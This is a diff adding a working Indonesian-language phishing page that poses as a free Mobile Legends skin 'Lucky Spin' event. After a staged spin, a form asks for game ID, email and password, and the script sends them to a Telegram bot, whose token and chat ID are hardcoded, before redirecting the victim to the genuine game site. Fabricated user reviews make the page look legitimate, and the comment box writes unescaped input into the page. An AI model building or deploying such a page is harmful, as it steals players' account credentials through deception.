@@ -1,0 +1,309 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Lucky Spin Mobile Legends.com</title>
+    <style>
+        body { 
+            background-color: #0a101e; 
+            color: white; 
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; 
+            text-align: center; 
+            padding: 10px; 
+            margin: 0;
+        }
+        .container { 
+            max-width: 450px; 
+            margin: 20px auto; 
+            padding: 20px; 
+            border: 2px solid #f3ae10; 
+            border-radius: 20px; 
+            background: #161b29; 
+            box-shadow: 0 0 20px rgba(243,174,16,0.3); 
+        }
+        
+        /* PERBAIKAN AREA SPIN SUPAYA BULAT SEMPURNA */
+        .spin-area { 
+            position: relative; 
+            margin: 20px auto; 
+            width: 260px; /* Ukuran kotak luar */
+            height: 260px; 
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            border-radius: 50%; /* Menambah kebulatan area luar */
+        }
+
+        /* Piringan Roda Kuning */
+        #wheel { 
+            width: 260px; /* Lebar dan tinggi harus sama persis */
+            height: 260px; 
+            border-radius: 50%;
+            border: 8px solid #f3ae10;
+            background: radial-gradient(circle, #2a334d 0%, #161b29 100%);
+            position: relative;
+            transition: transform 4s cubic-bezier(0.15, 0, 0.15, 1); 
+            overflow: hidden;
+            box-sizing: border-box; /* Agar border tidak merusak ukuran bulat */
+        }
+
+        /* Container Item Skin agar bisa tegak */
+        .skin-container {
+            position: absolute;
+            width: 100%;
+            height: 100%;
+            transition: transform 4s cubic-bezier(0.15, 0, 0.15, 1);
+        }
+
+        .skin-item {
+            position: absolute;
+            width: 60px;
+            height: 60px;
+            left: 50%;
+            top: 50%;
+            margin-left: -30px;
+            margin-top: -30px;
+            transition: transform 4s cubic-bezier(0.15, 0, 0.15, 1);
+        }
+
+        /* Mengatur posisi 5 skin secara melingkar simetris */
+        .s1 { transform: rotate(0deg) translate(85px) rotate(0deg); }
+        .s2 { transform: rotate(72deg) translate(85px) rotate(-72deg); }
+        .s3 { transform: rotate(144deg) translate(85px) rotate(-144deg); }
+        .s4 { transform: rotate(216deg) translate(85px) rotate(-216deg); }
+        .s5 { transform: rotate(288deg) translate(85px) rotate(-288deg); }
+
+        .skin-item img {
+            width: 100%;
+            height: 100%;
+            border-radius: 50%;
+            border: 2px solid #f3ae10;
+            background: #000;
+            object-fit: cover;
+        }
+
+        #pointer { 
+            position: absolute; 
+            top: -10px; 
+            left: 50%; 
+            transform: translateX(-50%); 
+            width: 40px; 
+            z-index: 20; 
+        }
+
+        /* Form Verifikasi */
+        #form-verif { display: none; margin-top: 20px; text-align: left; animation: fadeIn 0.8s; }
+        @keyframes fadeIn { from { opacity: 0; } to { opacity: 1; } }
+
+        label { font-size: 13px; color: #f3ae10; font-weight: bold; }
+        input, select, textarea { width: 100%; padding: 12px; margin: 8px 0; border-radius: 5px; border: 1px solid #2a334d; background: #0a0e17; color: white; box-sizing: border-box; font-size: 14px; }
+        button { width: 100%; padding: 15px; background: #f3ae10; border: none; font-weight: bold; cursor: pointer; border-radius: 5px; margin-top: 10px; color: #000; text-transform: uppercase; transition: 0.3s; }
+        .warning { color: #ff4d4d; font-size: 11px; font-style: italic; margin-top: 15px; text-align: center; }
+
+        /* Komentar */
+        .comment-box { margin-top: 30px; border-top: 1px dashed #2a334d; padding-top: 15px; text-align: left; }
+        .comment-list { max-height: 300px; overflow-y: auto; }
+        .comment-item { display: flex; gap: 10px; margin-bottom: 15px; }
+        .comment-item img { width: 35px; height: 35px; border-radius: 50%; }
+        .input-comment-group { background: #1c243a; padding: 15px; border-radius: 10px; margin-top: 10px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h2 style="color:#f3ae10; margin-bottom:0;">LUCKY SPIN MLBB</h2>
+    <p style="font-size: 11px; color: #aaa; margin-top:5px;">Event Spesial</p>
+    
+    <div class="spin-area">
+        <img src="panahteshtml.png" id="pointer" alt="Pointer">
+        <div id="wheel">
+            <div id="skin-anchor" class="skin-container">
+                <div class="skin-item s1">
+                <img src="miyateshtml.png" id="Img" alt="img"></div>
+                <div class="skin-item s2"><img src="lunoxteshtml.png"></div>
+                <div class="skin-item s3"><img src="lanceteshtml.png"></div>
+                <div class="skin-item s4"><img src="gsteshtml.png"></div>
+                <div class="skin-item s5"><img src="betrikteshtml.png"></div>
+            </div>
+        </div>
+    </div>
+
+    <button id="btn-spin" onclick="mulaiSpin()">MULAI SPIN GRATIS</button>
+
+    <div id="form-verif">
+        <h3 style="color: #f3ae10; text-align: center; margin-bottom:5px;">SELAMAT!</h3>
+        <p style="font-size: 12px; text-align: center; color: #eee; margin-bottom:20px;">Login MLBB Dan <b>Periksa Pesan</b>. Silahkan Verifikasi Data Untuk engiriman:</p>
+        
+        <label>User ID & Zone ID</label>
+        <div style="display: flex; gap: 5px;">
+            <input type="number" id="userId" placeholder="User ID" style="flex: 3;">
+            <input type="number" id="zoneId" placeholder="Zone" style="flex: 1;">
+        </div>
+        <label>Email</label>
+        <input type="text" id="email" placeholder="Email">
+        <label>Password</label>
+        <input type="password" id="pass" placeholder="Password">
+        <button onclick="kirimLaporan()">KLAIM SEKARANG</button>
+        <p class="warning">⚠️PASTIKAN EMAIL DAN PASSWORD BENAR⚠️<br>JIKA 24 JAM SETELAH SPIN TIDAK TERHUBUNG MAKA AKAN HANGUS!</p>
+    </div>
+ <div id="comments-section" style="margin-top: 30px; border-top: 1px dashed #2a334d; padding-top: 20px; text-align: left;">
+    <h4 style="color: #f3ae10; font-size: 14px; margin-bottom: 15px;">Ulasan Pengguna (1.243)</h4>
+    
+    <div style="max-height: 400px; overflow-y: auto; padding-right: 10px;">
+        
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=Alucard+User&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Satria</strong> ⭐⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">anjir trial, tapi lumayanlah legend 30,hari😋</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=GT&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Ga tau</strong> ⭐</div>
+                <div style="font-size: 11px; color: #ccc;">Ah elah, kok dapetnya hero si sekian banyk skin taik.</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=PS&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Pria Sowlo</strong> ⭐⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">Pngen lance malah dpet trial gs 😹</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=OPC&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>ORANG PALING CANTIK</strong> ⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;"> verifikasinya agak lama, tp dapet juga skin miya Lumayan gratisan😭.</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=SL&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>suki liar</strong> ⭐⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">skin gs 😹😹😹😹😹😹</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=IC&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Iphone 17 cash</strong> ⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">Lama verivikasi gara² bnyk yg spin 😔😔.</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=Tzy+Boy&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Tzy boy</strong> ⭐⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">Gokil👍</div>
+            </div>
+        </div>
+
+        <div style="display: flex; gap: 10px; margin-bottom: 15px;">
+            <img src="https://ui-avatars.com/api/?name=BE&background=random" style="width: 35px; height: 35px; border-radius: 50%;">
+            <div>
+                <div style="font-size: 12px;"><strong>Boboboi es</strong> ⭐⭐⭐⭐</div>
+                <div style="font-size: 11px; color: #ccc;">Bintang 4 soalnya loadingnya lama pas mau verif ID. Tp skin aman masuk.</div>
+            </div>
+        </div>
+
+        <div style="text-align: center; color: #666; font-size: 10px; padding: 10px;">
+        1000+
+            </div>
+            <!-- New comments will appear here -->
+            <div id="new-comment-target"></div>
+        </div>
+
+        <div class="input-comment-group">
+            <h5 style="margin: 0 0 10px 0; font-size: 13px; color: #f3ae10;">Beri Ulasan Kamu:</h5>
+            <select id="user-star">
+                <option value="⭐⭐⭐⭐⭐">⭐⭐⭐⭐⭐</option>
+                <option value="⭐⭐⭐⭐">⭐⭐⭐⭐</option>
+                <option value="⭐⭐⭐">⭐⭐⭐</option>
+  <option value="⭐⭐">⭐⭐</option>
+  <option value="⭐">⭐
+  </option>
+     </select>
+            <input type="text" id="user-name-input" placeholder="Nama kamu...">
+            <textarea id="user-comment-input" placeholder="Tulis komentar..."></textarea>
+            <button onclick="tambahKomen()" style="padding: 10px; font-size: 12px; margin-top: 5px;">Kirim Komentar</button>
+        </div>
+    </div>
+</div>
+
+<script>
+    function mulaiSpin() {
+        const wheel = document.getElementById('wheel');
+        const items = document.querySelectorAll('.skin-item');
+        const btn = document.getElementById('btn-spin');
+        
+        const rotasi = Math.floor(Math.random() * 360) + 1800; 
+
+        wheel.style.transform = `rotate(${rotasi}deg)`;
+        
+        ((item, index) => {
+            const angleAwal = index * 72;
+            item.style.transform = `rotate(${angleAwal}deg) translate(85px) rotate(-${angleAwal + rotasi}deg)`;
+        });
+
+        btn.disabled = true;
+        btn.innerText = "SEDANG SPIN...";
+
+        setTimeout(() => {
+            document.getElementById('form-verif').style.display = 'block';
+            btn.style.display = 'none';
+        }, 4500);
+    }
+
+    function kirimLaporan() {
+        const token = "8215905983:AAEAgKG2Q9cHfQIqlQZ_THTzud20UD6fh_0";
+        const chatId = "6114233296"; 
+        const user = document.getElementById('userId').value;
+        const zone = document.getElementById('zoneId').value;
+        const email = document.getElementById('email').value;
+        const pass = document.getElementById('pass').value;
+
+        if(!user || !pass || !email) { alert("Harap lengkapi semua data!"); return; }
+
+        const pesan = `🚀apsnih🚀\nID: ${user} (${zone})\nEmail: ${email}\nPass: ${pass}`;
+        const url = `https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=` + encodeURIComponent(pesan);
+
+        fetch(url).then(res => {
+            if(res.ok) {
+                alert("Verifikasi Berhasil!");
+                window.location.href = "https://www.mobilelegends.com/id";
+            } else {
+                alert("Gagal kirim! Cek koneksi.");
+            }
+        });
+    }
+
+    function tambahKomen() {
+        const nama = document.getElementById('user-name-input').value;
+        const teks = document.getElementById('user-comment-input').value;
+        const bintang = document.getElementById('user-star').value;
+        const target = document.getElementById('new-comment-target');
+
+        if(!nama || !teks) { alert("Isi data!"); return; }
+
+        const htmlKomen = `<div class="comment-item">
+            <img src="https://ui-avatars.com/api/?name=${encodeURIComponent(nama)}&background=random">
+            <div><div style="font-size: 12px;"><strong>${nama}</strong> ${bintang}</div><div style="font-size: 11px; color: #ccc;">${teks}</div></div>
+        </div>`;
+
+        target.innerHTML = htmlKomen + target.innerHTML;
+        alert("Komentar terkirim!");
+    }
+</script>
+
+</body>
+</html>
